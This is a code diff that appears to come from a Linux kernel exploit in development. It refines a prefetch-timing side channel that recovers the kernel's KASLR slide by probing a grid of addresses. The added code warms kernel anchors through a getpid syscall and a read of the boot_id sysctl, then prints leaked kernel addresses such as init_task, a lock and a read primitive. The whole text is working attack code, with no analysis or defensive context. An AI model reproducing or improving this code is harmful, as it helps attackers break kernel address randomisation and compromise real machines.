@@ -381,17 +381,27 @@ static uint64_t slide_prefetch_best(uint64_t va)
 static void slide_diag_dump(void)
 {
     const uint64_t hi = VMEMMAP_START - 0x4100000ULL;
-    /* grid MUST start at _text: the link address is 0x80000 into its 2MB
-     * block, so a region-aligned grid never probes the image anchors. */
     for (uint64_t va = KIMAGE_TEXT_BASE; va < hi; va += 0x200000ULL) {
-        uint64_t m = slide_prefetch_best(va + 0x100000ULL);
         uint64_t a = slide_prefetch_first(va + 0x2000ULL);
-        uint64_t b = slide_prefetch_first(va + 0x1980000ULL);
-        uint64_t c = slide_prefetch_first(va + 0x2b87000ULL);
-        pr_info("DIAG %016llx m=%llu a=%llu b=%llu c=%llu\n",
-                (unsigned long long)va, (unsigned long long)m,
-                (unsigned long long)a, (unsigned long long)b,
-                (unsigned long long)c);
+        uint64_t b, c, d;
+        /* warm the anchors we can force: sys_call_table by a syscall,
+         * random_table by reading the boot_id sysctl */
+        (void)syscall(SYS_getpid);
+        b = slide_prefetch_first(va + 0x1980000ULL);
+        c = slide_prefetch_first(va + 0x2b87000ULL);
+        {
+            int fd = open("/proc/sys/kernel/random/boot_id", O_RDONLY | O_CLOEXEC);
+            if (fd >= 0) {
+                char buf[8];
+                (void)read(fd, buf, sizeof(buf));
+                close(fd);
+            }
+        }
+        d = slide_prefetch_first(va + 0x2c4d000ULL);
+        pr_info("DIAG %016llx a=%llu b=%llu c=%llu d=%llu\n",
+                (unsigned long long)va, (unsigned long long)a,
+                (unsigned long long)b, (unsigned long long)c,
+                (unsigned long long)d);
     }
 }
 
@@ -568,8 +578,9 @@ static void slide_stamp_prepare(void) {
     pr_info("slide stamp off=%#x\n", slide_stamp_off);
   }
   slide_stamp_build(0);
-  pr_info("slide stamp: leak_p=%016llx bootid_data=%016llx task=%016llx "
-          "lock=%016llx\n",
+  pr_info("slide stamp: C=%016llx leak_p=%016llx bootid_data=%016llx "
+          "task=%016llx lock=%016llx\n",
+          (unsigned long long)(SLIDE_SYSCTL_BOOTID_IMAGE + slide_slide),
           (unsigned long long)(SLIDE_READ_PAIR_IMAGE + slide_slide),
           (unsigned long long)(SLIDE_RANDOM_BOOT_ID_DATA_IMAGE + slide_slide),
           (unsigned long long)(SLIDE_INIT_TASK_IMAGE + slide_slide),
